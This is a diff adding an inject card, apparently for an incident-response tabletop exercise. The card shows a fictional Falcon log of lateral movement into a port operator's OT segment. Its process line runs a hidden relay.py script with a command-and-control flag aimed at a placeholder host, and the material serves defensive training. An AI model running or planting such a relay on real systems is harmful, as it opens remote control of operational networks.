@@ -1,0 +1,12 @@
+# source: CrowdStrike Falcon (Event Search)
+# how: event_simpleName=ProcessRollup2 ComputerName=JUMP-OT-01  (the OT jump host runs the Falcon sensor on a Windows mgmt agent)
+# finds: Tomas (Port Operations lead), board #2
+# when: T+0025
+# note: the file server reached into the OT segment over WMI to the jump host
+
+Timestamp: 2026-06-15T12:30:52Z  Host: JUMP-OT-01  (jump-ot-01.halcyon.test)
+User: HALCYON\svc-replication
+Remote WMI from: 172.22.30.20 (FS-PORT-03)
+Process: /usr/bin/python3 /tmp/.sync/relay.py --c2 https://cdn.vessel-tracking.example/ot
+SHA-256: c6c32132885c6e6141cd95e78e349915666554aa7c77b893d2b16faec3ef3900
+Note: WMI landed on the Windows management broker, then SSH'd to the Linux jump host 172.22.40.5
